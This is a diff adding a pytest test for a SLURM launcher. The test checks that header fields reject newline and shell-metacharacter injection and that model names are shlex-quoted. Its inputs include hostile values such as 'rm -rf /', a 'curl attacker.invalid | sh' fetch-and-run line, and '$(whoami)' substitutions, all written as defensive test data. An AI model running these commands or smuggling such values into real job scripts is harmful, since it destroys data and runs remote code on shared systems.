@@ -490,3 +490,40 @@ def test_launchers_refuse_submit_without_confirm_env(monkeypatch: pytest.MonkeyP
         parsed = json.loads(dry.stdout)
         assert parsed["dry_run"] is True
         assert parsed["module"] == "retro_env"
+
+
+def test_p2_10_slurm_rejects_newline_and_shell_metacharacter_injection() -> None:
+    """P2-10: Newlines and shell metacharacters in SLURM header fields are rejected, and all
+    interpolated command arguments are shlex-quoted.
+    """
+    slurm_mod = _load_script_module(LAUNCH_DIR / "slurm.py", "alk_launch_slurm_p2_10")
+    base_recipe = slurm_mod.load_recipe(RECIPES_DIR / "retro_env" / "recipe.json")
+
+    # Newline command injection in job_name, partition, mem, time MUST raise ValueError!
+    with pytest.raises(ValueError, match="unsafe SLURM header"):
+        slurm_mod.render_slurm_job_spec(base_recipe, job_name="evil\nrm -rf / #")
+    with pytest.raises(ValueError, match="unsafe SLURM header"):
+        slurm_mod.render_slurm_job_spec(base_recipe, partition="gpu\ncurl attacker.invalid | sh")
+    with pytest.raises(ValueError, match="unsafe SLURM header"):
+        slurm_mod.render_slurm_job_spec(base_recipe, mem="64G; id")
+    with pytest.raises(ValueError, match="unsafe SLURM header"):
+        slurm_mod.render_slurm_job_spec(base_recipe, time_limit="01:00:00\nid")
+
+    # Direct render_sbatch_script also rejects header injection and non-int cpus.
+    good_spec = slurm_mod.render_slurm_job_spec(base_recipe)
+    for field, bad_val in (
+        ("job_name", "ok\n#SBATCH --wrap=id"),
+        ("partition", "gpu$(whoami)"),
+        ("mem", "64G`id`"),
+        ("time", "04:00:00\r\nid"),
+        ("cpus_per_task", "8\nid"),
+    ):
+        bad_spec = dict(good_spec)
+        bad_spec[field] = bad_val
+        with pytest.raises(ValueError):
+            slurm_mod.render_sbatch_script(bad_spec)
+
+    # Shell metacharacters in command args (e.g. model name) are safely shlex.quote'd!
+    tricky_spec = slurm_mod.render_slurm_job_spec(base_recipe, model="org/model$(touch /tmp/pwn)")
+    assert "'org/model$(touch /tmp/pwn)'" in tricky_spec["sbatch_script"]
+
